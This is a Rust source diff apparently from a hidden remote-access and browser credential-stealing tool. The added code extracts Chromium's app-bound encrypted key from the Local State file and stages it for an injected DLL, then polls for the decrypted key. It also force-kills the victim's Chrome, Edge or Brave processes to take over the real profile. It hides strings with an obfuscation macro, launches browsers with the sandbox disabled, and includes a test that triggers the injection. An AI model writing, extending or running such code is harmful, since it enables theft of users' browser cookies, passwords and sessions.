@@ -167,6 +167,31 @@ fn patch_local_state_abe(target_local_state: &std::path::Path, prog_lower: &str)
         return Ok(());
     };
 
+    // Extract the encrypted key and write it to temp for the payload
+    let json: serde_json::Value = serde_json::from_str(&content)?;
+    if let Some(b64_key) = json.pointer("/os_crypt/app_bound_encrypted_key").and_then(|v| v.as_str()) {
+        if let Ok(mut decoded) = base64::Engine::decode(&base64::engine::general_purpose::STANDARD, b64_key) {
+            if decoded.len() > 4 {
+                decoded.drain(0..4); // Strip 4-byte prefix like "APPB"
+                let temp_dir = std::env::temp_dir();
+                let enc_file = temp_dir.join("cumster_abe_encrypted.bin");
+                if let Err(e) = std::fs::write(&enc_file, &decoded) {
+                    crate::debug_log::log_debug(&format!("patch_local_state_abe: Failed to write encrypted key file: {:?}", e));
+                    return Ok(());
+                }
+            } else {
+                crate::debug_log::log_debug("patch_local_state_abe: Decoded ABE key too short");
+                return Ok(());
+            }
+        } else {
+            crate::debug_log::log_debug("patch_local_state_abe: Failed to decode ABE key from base64");
+            return Ok(());
+        }
+    } else {
+        crate::debug_log::log_debug("patch_local_state_abe: Could not parse app_bound_encrypted_key from Local State");
+        return Ok(());
+    }
+
     use windows::Win32::System::Threading::{CreateProcessW, PROCESS_INFORMATION, STARTUPINFOW, CREATE_SUSPENDED};
     use windows::Win32::Foundation::{BOOL, HANDLE, CloseHandle};
     use windows::core::{PCWSTR, PWSTR};
@@ -254,6 +279,14 @@ fn patch_local_state_abe(target_local_state: &std::path::Path, prog_lower: &str)
     // Now check if our DLL successfully dropped the key
     let temp_dir = std::env::temp_dir();
     let key_file = temp_dir.join("cumster_abe_key.bin");
+    
+    crate::debug_log::log_debug("patch_local_state_abe: Polling for cumster_abe_key.bin to be created by payload...");
+    for _ in 0..60 {
+        if key_file.exists() {
+            break;
+        }
+        std::thread::sleep(std::time::Duration::from_millis(50));
+    }
     
     if key_file.exists() {
         crate::debug_log::log_debug("patch_local_state_abe: SUCCESS! Extracted ABE key.");
@@ -377,6 +410,52 @@ fn seed_avnc_profile(prog_lower: &str, target_user_data: &std::path::Path) {
 }
 
 #[cfg(windows)]
+fn terminate_browser_processes(prog_lower: &str) {
+    use windows::Win32::System::Diagnostics::ToolHelp::{CreateToolhelp32Snapshot, Process32FirstW, Process32NextW, PROCESSENTRY32W, TH32CS_SNAPPROCESS};
+    use windows::Win32::System::Threading::{OpenProcess, TerminateProcess, PROCESS_TERMINATE};
+    use windows::Win32::Foundation::BOOL;
+
+    let target_exe = if prog_lower.contains("chrome") {
+        "chrome.exe"
+    } else if prog_lower.contains("msedge") {
+        "msedge.exe"
+    } else if prog_lower.contains("brave") {
+        "brave.exe"
+    } else {
+        return;
+    };
+
+    crate::debug_log::log_debug(&format!("terminate_browser_processes: Terminating all processes for {}", target_exe));
+
+    unsafe {
+        let snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+        if let Ok(snapshot) = snapshot {
+            if !snapshot.is_invalid() {
+                let mut pe32 = PROCESSENTRY32W::default();
+                pe32.dwSize = std::mem::size_of::<PROCESSENTRY32W>() as u32;
+                if Process32FirstW(snapshot, &mut pe32).is_ok() {
+                    loop {
+                        let name = String::from_utf16_lossy(&pe32.szExeFile);
+                        let name_clean = name.trim_matches('\0').to_lowercase();
+                        if name_clean == target_exe {
+                            crate::debug_log::log_debug(&format!("terminate_browser_processes: Found matching process {} (PID={})", name_clean, pe32.th32ProcessID));
+                            if let Ok(h) = OpenProcess(PROCESS_TERMINATE, BOOL(0), pe32.th32ProcessID) {
+                                let _ = TerminateProcess(h, 0);
+                                let _ = CloseHandle(h);
+                            }
+                        }
+                        if Process32NextW(snapshot, &mut pe32).is_err() {
+                            break;
+                        }
+                    }
+                }
+                let _ = CloseHandle(snapshot);
+            }
+        }
+    }
+}
+
+#[cfg(windows)]
 pub fn spawn_isolated_app(
     raw_path: &str,
     job_guard: &mut JobGuard,
@@ -398,6 +477,13 @@ pub fn spawn_isolated_app(
     let resolved_program = paths::resolve_browser_path(&program);
     crate::debug_log::log_debug(&format!("spawn_isolated_app: Spawning isolated program: '{}' with args {:?}", resolved_program, args));
 
+    // Support --isolate parameter to run the isolated, stealthy profile instead of real profile
+    let mut use_real_profile = true;
+    if let Some(pos) = args.iter().position(|x| x == "--isolate") {
+        args.remove(pos);
+        use_real_profile = false;
+    }
+
     let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str())
         .unwrap_or_else(|_| std::env::temp_dir().to_string_lossy().to_string());
     
@@ -414,16 +500,22 @@ pub fn spawn_isolated_app(
     let is_chromium = prog_lower.contains("chrome") || prog_lower.contains("msedge") || prog_lower.contains("brave");
     
     if is_chromium {
-        let user_data = if prog_lower.contains("chrome") {
-            avnc_localappdata.join(obf_macro::obf!("Google").as_str()).join(obf_macro::obf!("Chrome").as_str()).join(obf_macro::obf!("User Data").as_str())
-        } else if prog_lower.contains("msedge") {
-            avnc_localappdata.join(obf_macro::obf!("Microsoft").as_str()).join(obf_macro::obf!("Edge").as_str()).join(obf_macro::obf!("User Data").as_str())
+        if use_real_profile {
+            terminate_browser_processes(&prog_lower);
+            // Wait 500ms for browser processes to release their file locks
+            std::thread::sleep(std::time::Duration::from_millis(500));
         } else {
-            avnc_localappdata.join(obf_macro::obf!("BraveSoftware").as_str()).join(obf_macro::obf!("Brave-Browser").as_str()).join(obf_macro::obf!("User Data").as_str())
-        };
-        let _ = std::fs::create_dir_all(&user_data);
-        seed_avnc_profile(&prog_lower, &user_data);
-        args.push(format!("--user-data-dir=\"{}\"", user_data.to_string_lossy()));
+            let user_data = if prog_lower.contains("chrome") {
+                avnc_localappdata.join(obf_macro::obf!("Google").as_str()).join(obf_macro::obf!("Chrome").as_str()).join(obf_macro::obf!("User Data").as_str())
+            } else if prog_lower.contains("msedge") {
+                avnc_localappdata.join(obf_macro::obf!("Microsoft").as_str()).join(obf_macro::obf!("Edge").as_str()).join(obf_macro::obf!("User Data").as_str())
+            } else {
+                avnc_localappdata.join(obf_macro::obf!("BraveSoftware").as_str()).join(obf_macro::obf!("Brave-Browser").as_str()).join(obf_macro::obf!("User Data").as_str())
+            };
+            let _ = std::fs::create_dir_all(&user_data);
+            seed_avnc_profile(&prog_lower, &user_data);
+            args.push(format!("--user-data-dir=\"{}\"", user_data.to_string_lossy()));
+        }
         args.push(obf_macro::obf!("--no-first-run").as_str().to_string());
         args.push(obf_macro::obf!("--no-default-browser-check").as_str().to_string());
         args.push(obf_macro::obf!("--no-sandbox").as_str().to_string());
@@ -727,5 +819,23 @@ mod tests {
         let (prog, args) = parse_command_line(r#"C:\MySpace\app.exe --my-arg="some spaced arg""#);
         assert_eq!(prog, r#"C:\MySpace\app.exe"#);
         assert_eq!(args, vec![r#"--my-arg=some spaced arg"#.to_string()]);
+    }
+    
+    #[test]
+    fn test_spawn_isolated_app_chrome_abe() {
+        let mut job_guard = super::JobGuard { handle: None, terminate_on_drop: true };
+        unsafe {
+            if let Ok(job) = windows::Win32::System::JobObjects::CreateJobObjectW(None, None) {
+                job_guard.handle = Some(job);
+            }
+        }
+        
+        // This will launch Brave, trigger the ABE patching, wait for the DLL to be injected, patch the local state, and write to our debug log
+        let res = super::spawn_isolated_app("brave.exe", &mut job_guard, None);
+        
+        // We just let it run for a bit to ensure injection completes, then JobGuard drops and kills it
+        std::thread::sleep(std::time::Duration::from_secs(3));
+        
+        assert!(res.is_ok(), "Failed to spawn isolated app: {:?}", res);
     }
 }
